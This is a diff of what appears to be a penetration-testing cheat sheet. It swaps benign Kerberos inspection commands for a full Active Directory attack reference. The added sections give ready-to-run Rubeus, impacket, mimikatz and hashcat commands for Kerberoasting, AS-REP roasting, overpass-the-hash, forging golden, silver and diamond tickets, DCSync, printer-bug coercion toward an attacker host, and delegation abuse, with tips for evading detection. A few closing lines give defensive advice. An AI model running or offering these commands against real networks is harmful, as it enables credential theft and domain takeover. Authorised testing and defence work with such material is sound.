@@ -37,59 +37,53 @@ Windows commands run in the current logon session. Directory queries require the
 
 <details open>
 
-<summary>Ticket & Domain Context</summary>
+<summary>SPN Discovery &amp; Enumeration</summary>
 
-{% code title="Inspect cached tickets in the current Windows session" overflow="wrap" %}
-```powershell
-klist
+{% code title="No special privileges — any domain user can query SPNs" overflow="wrap" %}
+```text
+setspn -T domain.com -Q */*
 ```
 {% endcode %}
 
-{% code title="Inspect the cached ticket-granting ticket" overflow="wrap" %}
-```powershell
-klist tgt
+{% code title="User-account SPNs matter — machine accounts have 120-char random passwords" overflow="wrap" %}
+```text
+Get-ADUser -Filter {ServicePrincipalName -ne "$null"} -Properties ServicePrincipalName | Select Name,ServicePrincipalName
 ```
 {% endcode %}
 
-{% code title="Locate a domain controller" overflow="wrap" %}
-```powershell
-nltest /dsgetdc:demo.example
+{% code title="PowerView function — no Rubeus/binary needed" overflow="wrap" %}
+```text
+Get-DomainUser -SPN | Select samaccountname,serviceprincipalname
 ```
 {% endcode %}
 
-{% code title="Request a ticket for a specific service principal" overflow="wrap" %}
-```powershell
-klist get HTTP/web.demo.example
+{% code title="Drop -request to enumerate only; recon before noisy roasting" overflow="wrap" %}
+```text
+python3 GetUserSPNs.py domain.com/user:password -dc-ip <DC_IP>
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Service Account Exposure</summary>
-
-{% code title="Find user accounts holding service principals" overflow="wrap" %}
-```powershell
-Get-ADUser -LDAPFilter '(servicePrincipalName=*)' -Properties ServicePrincipalName,PasswordLastSet | Select-Object SamAccountName,ServicePrincipalName,PasswordLastSet
+{% code title="UAC flag 0x400000 / DONT_REQ_PREAUTH" overflow="wrap" %}
+```text
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} -Properties DoesNotRequirePreAuth
 ```
 {% endcode %}
 
-{% code title="Find accounts with Kerberos preauthentication disabled" overflow="wrap" %}
-```powershell
-Get-ADUser -Filter 'DoesNotRequirePreAuth -eq $true' -Properties DoesNotRequirePreAuth | Select-Object SamAccountName
+{% code title="Targets the userAccountControl pre-auth bit" overflow="wrap" %}
+```text
+Get-DomainUser -PreauthNotRequired -Verbose | Select samaccountname
 ```
 {% endcode %}
 
-{% code title="List service principals on a named account" overflow="wrap" %}
-```powershell
-setspn -L demo\websvc
+{% code title="TRUSTED_FOR_DELEGATION (UAC 0x80000) — high-value delegation targets" overflow="wrap" %}
+```text
+Get-DomainComputer -Unconstrained | Select dnshostname
 ```
 {% endcode %}
 
-{% code title="Check for duplicate service principals" overflow="wrap" %}
-```powershell
-setspn -X
+{% code title="msDS-AllowedToDelegateTo populated = constrained delegation" overflow="wrap" %}
+```text
+Get-DomainComputer -TrustedToAuth | Select dnshostname,msds-allowedtodelegateto
 ```
 {% endcode %}
 
@@ -97,29 +91,299 @@ setspn -X
 
 <details open>
 
-<summary>Delegation Paths</summary>
+<summary>Kerberoasting (TGS-REP)</summary>
 
-{% code title="Find user accounts trusted for unconstrained delegation" overflow="wrap" %}
-```powershell
-Get-ADUser -Filter 'TrustedForDelegation -eq $true' -Properties TrustedForDelegation | Select-Object SamAccountName
+{% code title="Service ticket is RC4/AES encrypted with the service account&#x27;s password hash" overflow="wrap" %}
+```text
+python3 GetUserSPNs.py domain.com/user:password -dc-ip <DC_IP> -request -outputfile kerb.hashes
 ```
 {% endcode %}
 
-{% code title="Find computers trusted for unconstrained delegation" overflow="wrap" %}
-```powershell
-Get-ADComputer -Filter 'TrustedForDelegation -eq $true' -Properties TrustedForDelegation | Select-Object Name
+{% code title="Avoids requesting every SPN at once (less Event ID 4769 noise)" overflow="wrap" %}
+```text
+GetUserSPNs.py domain.com/user:password -request-user svc_sql -outputfile svc_sql.hash
 ```
 {% endcode %}
 
-{% code title="Inspect constrained delegation targets on an account" overflow="wrap" %}
-```powershell
-Get-ADUser websvc -Properties msDS-AllowedToDelegateTo | Select-Object SamAccountName,msDS-AllowedToDelegateTo
+{% code title="/nowrap keeps the hash on one line for hashcat" overflow="wrap" %}
+```text
+Rubeus.exe kerberoast /outfile:hashes.txt /nowrap
 ```
 {% endcode %}
 
-{% code title="Inspect resource-based delegation access on a computer" overflow="wrap" %}
-```powershell
-Get-ADComputer APP01 -Properties PrincipalsAllowedToDelegateToAccount | Select-Object Name,PrincipalsAllowedToDelegateToAccount
+{% code title="Quieter than roasting the whole domain" overflow="wrap" %}
+```text
+Rubeus.exe kerberoast /user:svc_sql /domain:domain.com /nowrap
+```
+{% endcode %}
+
+{% code title="AES-encrypted tickets (mode 19700) crack far slower than RC4 (13100)" overflow="wrap" %}
+```text
+Rubeus.exe kerberoast /rc4opsec /tgtdeleg /nowrap
+```
+{% endcode %}
+
+{% code title="Recon — see which accounts still allow RC4 before roasting" overflow="wrap" %}
+```text
+Rubeus.exe kerberoast /stats
+```
+{% endcode %}
+
+{% code title="$krb5tgs$23$ prefix = RC4" overflow="wrap" %}
+```text
+hashcat -m 13100 -a 0 hashes.txt rockyou.txt
+```
+{% endcode %}
+
+{% code title="$krb5tgs$18$ = AES256, $krb5tgs$17$ = AES128" overflow="wrap" %}
+```text
+hashcat -m 19700 -a 0 hashes.txt rockyou.txt
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>AS-REP Roasting</summary>
+
+{% code title="No credentials needed — only a username list (DONT_REQ_PREAUTH accounts)" overflow="wrap" %}
+```text
+python3 GetNPUsers.py domain.com/ -dc-ip <DC_IP> -usersfile users.txt -no-pass -format hashcat -outputfile asrep.hashes
+```
+{% endcode %}
+
+{% code title="With valid creds, finds DONT_REQ_PREAUTH accounts itself" overflow="wrap" %}
+```text
+GetNPUsers.py domain.com/user:password -request -format hashcat -outputfile asrep.hashes
+```
+{% endcode %}
+
+{% code title="/format:hashcat outputs the $krb5asrep$ hash directly" overflow="wrap" %}
+```text
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt /nowrap
+```
+{% endcode %}
+
+{% code title="Quieter; single Event ID 4768 for AS-REQ" overflow="wrap" %}
+```text
+Rubeus.exe asreproast /user:jsmith /format:hashcat /nowrap
+```
+{% endcode %}
+
+{% code title="$krb5asrep$23$ prefix" overflow="wrap" %}
+```text
+hashcat -m 18200 -a 0 asrep.hashes rockyou.txt
+```
+{% endcode %}
+
+{% code title="Requires GenericWrite/GenericAll over the target; remember to revert" overflow="wrap" %}
+```text
+Set-DomainObject -Identity jsmith -XOR @{useraccountcontrol=4194304} -Verbose
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Overpass-the-Hash / Pass-the-Key</summary>
+
+{% code title="Uses RC4 etype — encrypts the AS-REQ timestamp with the NT hash" overflow="wrap" %}
+```text
+Rubeus.exe asktgt /user:Administrator /rc4:<NTLM_HASH> /domain:domain.com /ptt
+```
+{% endcode %}
+
+{% code title="Get AES keys from mimikatz sekurlsa::ekeys; /opsec mimics normal client behaviour" overflow="wrap" %}
+```text
+Rubeus.exe asktgt /user:Administrator /aes256:<AES256_KEY> /domain:domain.com /ptt /opsec
+```
+{% endcode %}
+
+{% code title="Linux equivalent of overpass-the-hash" overflow="wrap" %}
+```text
+python3 getTGT.py domain.com/Administrator -hashes :<NTLM_HASH> -dc-ip <DC_IP>
+```
+{% endcode %}
+
+{% code title="Pass-the-key — RC4-less, stealthier" overflow="wrap" %}
+```text
+python3 getTGT.py domain.com/Administrator -aesKey <AES256_KEY> -dc-ip <DC_IP>
+```
+{% endcode %}
+
+{% code title="Then run psexec.py -k -no-pass domain.com/Administrator@target" overflow="wrap" %}
+```text
+export KRB5CCNAME=Administrator.ccache
+```
+{% endcode %}
+
+{% code title="Prefer /aes256 over /ntlm to keep tickets AES-encrypted" overflow="wrap" %}
+```text
+mimikatz # sekurlsa::pth /user:Administrator /domain:domain.com /aes256:<KEY> /run:powershell.exe
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Golden &amp; Silver Tickets</summary>
+
+{% code title="Requires Domain Admin / replication rights" overflow="wrap" %}
+```text
+mimikatz # lsadump::dcsync /domain:domain.com /user:krbtgt
+```
+{% endcode %}
+
+{% code title="Use /aes256:&lt;key&gt; instead of /krbtgt for AES; default lifetime is 10 years" overflow="wrap" %}
+```text
+mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:S-1-5-21-... /krbtgt:<NTLM> /id:500 /ptt
+```
+{% endcode %}
+
+{% code title="RC4 Golden Tickets trigger encryption-downgrade detections" overflow="wrap" %}
+```text
+Rubeus.exe golden /aes256:<KRBTGT_AES> /user:Administrator /id:500 /domain:domain.com /sid:S-1-5-21-... /ptt
+```
+{% endcode %}
+
+{% code title="Add -aesKey for AES; load with KRB5CCNAME=Administrator.ccache" overflow="wrap" %}
+```text
+python3 ticketer.py -nthash <KRBTGT_NTLM> -domain-sid S-1-5-21-... -domain domain.com Administrator
+```
+{% endcode %}
+
+{% code title="Silver = service-scoped, no DC contact, far harder to detect than Golden" overflow="wrap" %}
+```text
+mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:<SID> /target:srv.domain.com /service:cifs /rc4:<MACHINE_NTLM> /ptt
+```
+{% endcode %}
+
+{% code title="Machine hash grants cifs/host/etc. on that single server" overflow="wrap" %}
+```text
+python3 ticketer.py -nthash <MACHINE_NTLM> -domain-sid <SID> -domain domain.com -spn cifs/srv.domain.com Administrator
+```
+{% endcode %}
+
+{% code title="More legitimate-looking than a Golden Ticket — uses a genuine AS-REQ" overflow="wrap" %}
+```text
+Rubeus.exe diamond /tgtdeleg /ticketuser:Administrator /ticketuserid:500 /krbkey:<KRBTGT_AES> /ptt
+```
+{% endcode %}
+
+{% code title="Embeds an authentic privileged PAC — defeats PAC validation checks" overflow="wrap" %}
+```text
+Rubeus.exe golden /sapphire ... /user:lowpriv /service:krbtgt ...
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Delegation Abuse</summary>
+
+{% code title="On an unconstrained host, inbound TGTs land in LSASS — capture and reuse them" overflow="wrap" %}
+```text
+Rubeus.exe monitor /interval:5 /nowrap
+```
+{% endcode %}
+
+{% code title="Combine with Rubeus monitor to capture the DC&#x27;s TGT, then DCSync" overflow="wrap" %}
+```text
+SpoolSample.exe DC$ ATTACKER_UNCONSTRAINED_HOST
+```
+{% endcode %}
+
+{% code title="Account has msDS-AllowedToDelegateTo set; the SPN service part can be swapped" overflow="wrap" %}
+```text
+python3 getST.py -spn cifs/target.domain.com -impersonate Administrator -dc-ip <DC_IP> domain.com/svc_account:password
+```
+{% endcode %}
+
+{% code title="/altservice exploits the unenforced service-class field to reach ldap/host/etc." overflow="wrap" %}
+```text
+Rubeus.exe s4u /user:svc_web /rc4:<HASH> /impersonateuser:Administrator /msdsspn:cifs/target.domain.com /altservice:host,ldap /ptt
+```
+{% endcode %}
+
+{% code title="Needs GenericWrite/GenericAll over TARGET$; classic MachineAccountQuota abuse" overflow="wrap" %}
+```text
+Set-DomainComputer -Identity TARGET$ -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}
+```
+{% endcode %}
+
+{% code title="Create FAKE01$ first via addcomputer.py (MAQ default = 10)" overflow="wrap" %}
+```text
+python3 rbcd.py -delegate-from FAKE01$ -delegate-to TARGET$ -action write domain.com/user:password
+```
+{% endcode %}
+
+{% code title="FAKE01$ now trusted to delegate to TARGET$ — full takeover of that host" overflow="wrap" %}
+```text
+python3 getST.py -spn cifs/TARGET.domain.com -impersonate Administrator domain.com/FAKE01$:password
+```
+{% endcode %}
+
+{% code title="Default ms-DS-MachineAccountQuota lets any domain user add 10 computers" overflow="wrap" %}
+```text
+python3 addcomputer.py -computer-name 'FAKE01$' -computer-pass 'Pass123' domain.com/user:password
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Ticket Handling &amp; Opsec</summary>
+
+{% code title="Pass-the-Ticket — works for TGT or TGS" overflow="wrap" %}
+```text
+Rubeus.exe ptt /ticket:<base64_or_kirbi>
+```
+{% endcode %}
+
+{% code title="Requires elevation; export with /service or /luid filters" overflow="wrap" %}
+```text
+Rubeus.exe dump /service:krbtgt /nowrap
+```
+{% endcode %}
+
+{% code title="Recon — spot delegatable TGTs and high-value sessions" overflow="wrap" %}
+```text
+Rubeus.exe triage
+```
+{% endcode %}
+
+{% code title="Move tickets between Rubeus (Windows) and impacket (Linux) workflows" overflow="wrap" %}
+```text
+python3 ticketConverter.py ticket.kirbi ticket.ccache
+```
+{% endcode %}
+
+{% code title="Verify a PtT/OPtH before launching follow-on tooling" overflow="wrap" %}
+```text
+klist  /  kerberos::list (mimikatz)  /  klist (Linux)
+```
+{% endcode %}
+
+{% code title="RC4-only requests stand out; AES blends with legitimate traffic" overflow="wrap" %}
+```text
+Rubeus.exe asktgt /user:u /aes256:<KEY> /opsec /nopreauth ...
+```
+{% endcode %}
+
+{% code title="Single reset keeps the old key valid (N-1) — two resets are required" overflow="wrap" %}
+```text
+kgtgt rotation: reset krbtgt twice (with replication between resets)
+```
+{% endcode %}
+
+{% code title="Enforce AES-only and use long (25+ char) gMSA service-account passwords" overflow="wrap" %}
+```text
+Monitor Event ID 4769 (TGS request) with RC4 etype 0x17 from non-standard accounts
 ```
 {% endcode %}
 
